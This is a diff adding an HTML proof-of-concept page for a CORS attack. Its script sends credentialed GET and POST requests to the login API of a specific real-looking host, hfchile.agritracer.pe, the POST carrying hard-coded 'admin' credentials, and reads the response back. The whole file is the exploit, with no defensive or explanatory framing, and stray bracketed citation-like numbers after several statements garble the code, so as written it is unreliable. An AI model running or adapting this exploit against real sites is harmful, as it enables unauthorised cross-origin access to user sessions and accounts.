@@ -1,0 +1,52 @@
+<html>
+ <body>
+     <h2>CORS PoC</h2>
+     <div id="demo">
+         <button type="button" onclick="corsGet()">Exploit GET</button>
+         <button type="button" onclick="corsPost()">Exploit POST</button>
+     </div>
+     <script>
+         function corsGet() {
+             var xhr = new XMLHttpRequest();
+             xhr.onreadystatechange = function() {
+                 if (this.readyState == 4) { // Check if request is complete
+                     if (this.status == 200) { // Check if request was successful
+                         document.getElementById("demo").innerHTML = alert("GET Success: " + this.responseText);
+                     } else {
+                         document.getElementById("demo").innerHTML = alert("GET Error: " + this.status + " " + this.statusText + "\nResponse: " + this.responseText);
+                     }
+                 }
+             };
+             xhr.open("GET", "https://hfchile.agritracer.pe/web-api/api/login", true);
+             xhr.withCredentials = true;
+             xhr.send();
+         }
+
+         function corsPost() {
+             var xhr = new XMLHttpRequest();
+             xhr.onreadystatechange = function() {
+                 if (this.readyState == 4) { // Check if request is complete
+                     if (this.status == 200) { // Check if request was successful
+                         document.getElementById("demo").innerHTML = alert("POST Success: " + this.responseText);
+                     } else {
+                         document.getElementById("demo").innerHTML = alert("POST Error: " + this.status + " " + this.statusText + "\nResponse: " + this.responseText);
+                     }
+                 }
+             };
+             xhr.open("POST", "https://hfchile.agritracer.pe/web-api/api/login", true);
+             xhr.withCredentials = true;
+             xhr.setRequestHeader("Content-Type", "application/json;charset=UTF-8"); [2, 3]
+             // For form data:
+             // xhr.setRequestHeader("Content-Type", "application/x-www-form-urlencoded"); [1, 2]
+
+             // Define the data you want to send in the POST request.
+             // Example for JSON data:
+             var postData = JSON.stringify({"loginOutputUsuario":"admin","passwordOutputUsuario":"1234567890"}); [3, 12]
+             // Example for form data:
+             // var postData = "username=testuser&password=testpassword"; [1, 5]
+
+             xhr.send(postData); [1, 4]
+         }
+     </script>
+ </body>
+</html>
